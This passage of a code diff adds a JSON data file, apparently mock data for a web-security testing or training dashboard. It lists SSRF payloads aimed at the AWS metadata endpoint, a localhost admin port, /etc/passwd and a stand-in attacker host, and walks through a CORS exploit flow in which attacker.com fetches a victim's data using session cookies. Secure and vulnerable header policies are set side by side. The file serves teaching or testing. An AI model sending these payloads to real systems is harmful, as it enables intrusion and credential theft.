+        "riskLevel": "high",
+        "reason": "Standard AWS EC2 metadata path"
+      },
+      {
+        "id": "s2",
+        "payload": "http://localhost:8080/admin",
+        "type": "localhost",
+        "riskLevel": "high",
+        "reason": "Common internal admin port"
+      },
+      {
+        "id": "s3",
+        "payload": "file:///etc/passwd",
+        "type": "metadata",
+        "riskLevel": "medium",
+        "reason": "Local file inclusion check"
+      },
+      {
+        "id": "s4",
+        "payload": "http://attacker-controlled-dns.com",
+        "type": "dns-rebind",
+        "riskLevel": "low",
+        "reason": "Test for DNS rebinding protection"
+      }
+    ],
+    "discoveredEndpoints": [
+      {
+        "id": "e1",
+        "url": "/api/internal/health",
+        "source": "Wayback",
+        "status": "interesting",
+        "lastSeen": "2 days ago"
+      },
+      {
+        "id": "e2",
+        "url": "/debug/metrics",
+        "source": "CommonCrawl",
+        "status": "interesting",
+        "lastSeen": "5 days ago"
+      },
+      {
+        "id": "e3",
+        "url": "http://169.254.169.254/latest/meta-data/",
+        "source": "GitHub",
+        "status": "internal",
+        "lastSeen": "1 week ago"
+      },
+      {
+        "id": "e4",
+        "url": "/metadata/instance",
+        "source": "Wayback",
+        "status": "internal",
+        "lastSeen": "3 days ago"
+      },
+      {
+        "id": "e5",
+        "url": "/static/images/logo.png",
+        "source": "CommonCrawl",
+        "status": "untested",
+        "lastSeen": "1 month ago"
+      }
+    ],
+    "exploitSteps": [
+      {
+        "id": 1,
+        "label": "Attacker Request",
+        "description": "Malicious site initiates request",
+        "source": "attacker.com",
+        "destination": "api.meadow.example",
+        "payload": "fetch('https://api.meadow.example/user')"
+      },
+      {
+        "id": 2,
+        "label": "Cookie Transmission",
+        "description": "Browser attaches session cookies automatically",
+        "source": "Browser",
+        "destination": "api.meadow.example",
+        "payload": "Cookie: session_id=xyz123"
+      },
+      {
+        "id": 3,
+        "label": "Data Leak",
+        "description": "Server responds with sensitive data",
+        "source": "api.meadow.example",
+        "destination": "attacker.com",
+        "payload": "JSON: { email: 'ceo@meadow.example' }"
+      }
+    ],
+    "securePolicy": [
+      {
+        "id": 1,
+        "content": "Access-Control-Allow-Origin: https://app.meadow.example",
+        "isVulnerable": false,
+        "type": "cors"
+      },
+      {
+        "id": 2,
+        "content": "Access-Control-Allow-Credentials: true",
+        "isVulnerable": false,
+        "type": "cors"
+      },
+      {
+        "id": 3,
+        "content": "Access-Control-Allow-Methods: GET, POST",
+        "isVulnerable": false,
+        "type": "cors"
+      },
+      {
+        "id": 4,
+        "content": "Content-Security-Policy: script-src 'self'",
+        "isVulnerable": false,
+        "type": "csp"
+      },
+      {
+        "id": 5,
+        "content": "X-Frame-Options: DENY",
+        "isVulnerable": false,
+        "type": "csp"
+      }
+    ],
+    "vulnerablePolicy": [
+      {
+        "id": 1,
+        "content": "Access-Control-Allow-Origin: *",
+        "isVulnerable": true,
+        "type": "cors",
+        "warning": "Wildcard Origin"
+      },
+      {
+        "id": 2,
+        "content": "Access-Control-Allow-Credentials: true",
+        "isVulnerable": true,
+        "type": "cors",
+        "warning": "Credential Leakage Risk"
+      },
+      {
+        "id": 3,
+        "content": "Access-Control-Allow-Methods: GET, POST, PUT, DELETE",
+        "isVulnerable": false,
+        "type": "cors"
+      },
+      {
+        "id": 4,
+        "content": "Content-Security-Policy: script-src * 'unsafe-inline'",
+        "isVulnerable": true,
+        "type": "csp",
+        "warning": "Untrusted Script Execution"
+      },
+      {
+        "id": 5,
+        "content": "X-Frame-Options: ALLOW-FROM *",
+        "isVulnerable": true,
+        "type": "csp",
+        "warning": "Clickjacking Risk"
+      }
+    ]
+  }
+}
